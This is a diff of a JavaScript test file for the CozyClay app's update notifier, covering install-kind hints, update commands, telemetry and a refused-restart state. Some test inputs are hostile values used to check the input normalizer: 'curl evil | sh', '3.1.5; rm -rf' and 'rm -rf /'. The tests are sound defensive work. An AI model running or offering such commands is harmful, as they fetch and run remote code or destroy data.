@@ -12,6 +12,8 @@ import {
 	createUpdatePoller, fetchUpdateInfo, nextUpdateState, normalizeUpdateInfo, readDismissed, reloadAfterRestart, requestRestart, startUpdate, updateBlocked, writeDismissed,
 } from "../src/update/update-client.js";
 import { noteNoticeShown, noteUpdateClicked, noteUpdatePolled, noteUpdateRestarted, updateTelemetrySeam } from "../src/update/update-telemetry.js";
+import { GLOBAL_COMMAND, hintText } from "../src/update/update-hint.js";
+import { updateCommandOf } from "../bin/update-kind.mjs";
 import * as friction from "../src/analytics-friction.js";
 import { agentTurnRunning, subscribeAgentTurns, trackAgentTurns } from "../src/workflow/agent-turn-telemetry.js";
 import { createAgentTransport, createMockTransport } from "../src/workflow/agent-client.js";
@@ -52,6 +54,7 @@ const settle = async () => { for (let i = 0; i < 5; i += 1) await Promise.resolv
 		["restarting here or in another tab", info({ phase: "restart_needed" }), { restart: "restarting" }, "restarting", []],
 		["the new launcher answered", info({ phase: "idle", status: "latest", current: "3.1.5" }), { restart: "restarted" }, "restarted", ["reload"]],
 		["the restart timed out", info({ phase: "restart_needed" }), { restart: "restart_timeout" }, "restart_timeout", ["copy_command"]],
+		["the launcher refused the restart", info({ phase: "restart_needed" }), { restart: "restart_refused" }, "restart_refused", ["restart", "copy_command"]],
 		["failed, retry possible", info({ phase: "failed", errorClass: "network", durationMs: 900 }), {}, "failed", ["retry", "copy_command"]],
 		["failed, no self-update", info({ phase: "failed", errorClass: "permission", canSelfUpdate: false }), {}, "failed", ["copy_command"]],
 		["no info", null, {}, "hidden", []],
@@ -61,18 +64,61 @@ const settle = async () => { for (let i = 0; i < 5; i += 1) await Promise.resolv
 		assert.equal(state.view, view, `${name}: view`);
 		assert.deepEqual(state.actions, actions, `${name}: actions`);
 	}
-	assert.equal(nextUpdateState(info({ kind: "npx" })).command, "npx cozyclay", "npx copies npx cozyclay");
+	assert.equal(nextUpdateState(info({ kind: "npx" })).command, "npx cozyclay@latest", "npx copies npx cozyclay@latest: a bare name may reuse the cached copy");
+	assert.equal(nextUpdateState(info({ summary: "New shots." })).summary, "New shots.", "the release summary reaches the notice");
+	assert.equal(info({ summary: "x".repeat(161) }).summary, null, "an overlong summary is dropped");
+	assert.equal(info({ summary: 42 }).summary, null, "a non-string summary is dropped");
 	assert.equal(nextUpdateState(info({ canSelfUpdate: false })).command, "npm install -g cozyclay@latest");
 	assert.equal(nextUpdateState(info({ phase: "restart_needed" })).command, "cclay", "restart copies cclay");
 	assert.equal(nextUpdateState(info({ phase: "failed", errorClass: "private" })).errorClass, "other", "an unknown error class reads as other");
 	assert.equal(nextUpdateState(info()).behind, "patch");
 	assert.deepEqual([behindOf("3.1.4", "3.2.0"), behindOf("2.0.2", "3.1.4"), behindOf("3.1.4", "3.1.9")], ["minor", "major", "patch"]);
 	const hostile = normalizeUpdateInfo(body({ latest: "3.1.5; rm -rf", notesUrl: "https://evil.example/v3.1.5", command: "curl evil | sh", kind: "weird", phase: "boom" }));
-	assert.deepEqual([hostile.latest, hostile.notesUrl, hostile.kind, hostile.phase, hostile.command], [null, null, "clone", "idle", "npm install -g cozyclay@latest"], "only closed values survive");
+	assert.deepEqual([hostile.latest, hostile.notesUrl, hostile.kind, hostile.phase, hostile.command], [null, null, "clone", "idle", "git pull"], "only closed values survive");
 	assert.equal(normalizeUpdateInfo(body({ notesUrl: "https://github.com/HaD0Yun/CozyClay/releases/tag/v9.9.9" })).notesUrl, null, "notes must name latest");
 	assert.equal(normalizeUpdateInfo("nope"), null);
 }
 console.log("PASS reducer: visible for outdated global/npx not dismissed; updating/restart/failed always; actions by kind and canSelfUpdate");
+
+// 1b. Install kind and host hint -> the chip's command, actions and dialog text (#1413).
+{
+	const rows = [
+		// [name, body over, actions, command, text pattern]
+		["installer start", { kind: "npx", install: "npx", host: "installer", canSelfUpdate: false }, ["later"], null, /^Close CozyClay and open it again\./],
+		["desktop start", { kind: "npx", install: "npx", host: "desktop", canSelfUpdate: false }, ["later"], null, /^Close CozyClay and open it again\./],
+		["store start", { install: "other", host: "store", canSelfUpdate: false }, ["later"], null, /^Update CozyClay in the store you installed it from\./],
+		["npx from a terminal", { kind: "npx", install: "npx", host: "none", canSelfUpdate: false }, ["copy_command", "later"], "npx cozyclay@latest", /`npx cozyclay@latest`/],
+		["project-local install", { install: "local", canSelfUpdate: false }, ["copy_command", "later"], "npm update cozyclay", /installed in a project folder/],
+		["other runner", { install: "other", canSelfUpdate: false }, ["later"], null, /the way you installed it, with cozyclay@latest/],
+		["real global, copy", { install: "global", canSelfUpdate: false }, ["copy_command", "later"], "npm install -g cozyclay@latest", null],
+		["real global, one-click", { install: "global" }, ["update_now", "later"], "npm install -g cozyclay@latest", null],
+	];
+	for (const [name, over, actions, command, text] of rows) {
+		const state = nextUpdateState(info(over));
+		assert.equal(state.view, "available", name);
+		assert.deepEqual([state.actions, state.command], [actions, command], name);
+		if (text) assert.match(hintText(state), text, name);
+		else assert.equal(hintText(state), null, `${name}: the command says it`);
+		for (const host of ["installer", "desktop", "store"]) if (over.host === host) assert.doesNotMatch(hintText(state), /npm|npx|terminal/, `${name}: no terminal command`);
+	}
+	const odd = info({ install: "rm -rf /", host: "evil", kind: "npx" });
+	assert.deepEqual([odd.install, odd.host, odd.command], ["npx", "none", "npx cozyclay@latest"], "an unknown install or host reads as the telemetry kind from a terminal");
+	assert.deepEqual([info({ kind: "global" }).install, info({ kind: "clone" }).install], ["global", "clone"]);
+	// The client's command table and the launcher's are the same table.
+	for (const install of ["clone", "npx", "global", "local", "other"]) {
+		for (const host of ["none", "installer", "desktop", "store"]) assert.equal(info({ install, host }).command, updateCommandOf(install, host), `${install}/${host}`);
+	}
+	assert.equal(GLOBAL_COMMAND, updateCommandOf("global"));
+	// The telemetry kind the chip sends is still the closed {global, npx, clone}.
+	friction.reset();
+	const sent = [];
+	const restore = updateTelemetrySeam((event, props) => sent.push({ event, props }), memoryStorage());
+	noteNoticeShown(nextUpdateState(info({ kind: "global", install: "local" })));
+	assert.deepEqual(sent, [{ event: "update:notice_shown", props: { kind: "global", behind: "patch" } }], "no new telemetry property");
+	restore();
+	friction.reset();
+}
+console.log("PASS host hint: installer/desktop say reopen, store says the store, npx@latest, local npm update, other plain text; same command table as the launcher");
 
 // 2. Busy gate: an agent turn, an in-progress export phase, a recording.
 {
@@ -515,16 +561,37 @@ console.log("PASS multi-tab: dismiss, install start and phase hints reach other 
 	assert.deepEqual([c.views.at(-1).actions, c.views.at(-1).command], [["copy_command"], "cclay"]);
 	c.poller.stop();
 
-	// A 409: nothing changes, nothing is hinted.
+	// A 409: the dialog says the restart did not start and names the command (#1413); nothing is hinted.
 	launcher.mode = "old"; launcher.refuse = true;
 	const endD = openChannel();
 	const d = tab(endD);
 	await advance(0);
 	assert.equal(await d.poller.restart(), null);
-	assert.equal(d.view(), "restart_needed");
+	assert.equal(d.view(), "restart_refused", "a refused restart is shown, not silent");
+	assert.deepEqual([d.views.at(-1).actions, d.views.at(-1).command], [["restart", "copy_command"], "cclay"], "try again, or copy the command");
 	assert.equal(endD.sent.length, 0);
+	launcher.refuse = false;
+	const retried = d.poller.restart();
+	await advance(0);
+	assert.equal(d.view(), "restarting", "a second press after a refusal tries again");
+	launcher.mode = "new";
+	await advance(RESTART_POLL_MS);
+	assert.equal(await retried, "ok");
+	launcher.restarts.length = 0;
 	assert.equal(await requestRestart(fetchImpl, {}), null, "no runtime: no request");
 	d.poller.stop();
+
+	// A refusal from a launcher that was already restarted by hand: its next answer takes the message away.
+	launcher.mode = "old"; launcher.refuse = true;
+	const e = tab(null);
+	await advance(0);
+	assert.equal(e.view(), "restart_needed");
+	launcher.mode = "new";
+	assert.equal(await e.poller.restart(), null);
+	await advance(0);
+	assert.deepEqual(e.views.slice(-2).map((state) => state.view), ["restart_refused", "hidden"], "the refusal asks the launcher again; on the new version there is nothing left to say");
+	launcher.refuse = false;
+	e.poller.stop();
 
 	// The dirty gate.
 	let reloads = 0;
@@ -544,7 +611,7 @@ console.log("PASS multi-tab: dismiss, install start and phase hints reach other 
 	restore();
 	friction.reset();
 }
-console.log("PASS restart: one POST, every tab waits through failed fetches for the new version, 30 s timeout, 409 no-op, dirty gate, update:restarted once");
+console.log("PASS restart: one POST, every tab waits through failed fetches for the new version, 30 s timeout, a 409 shown with the command and cleared once the launcher moved on, dirty gate, update:restarted once");
 
 // The restart target is the installed version, not the registry's latest (a newer release may appear while the
 // launcher waits), and the storage fallback's hint carries it to the other tab.
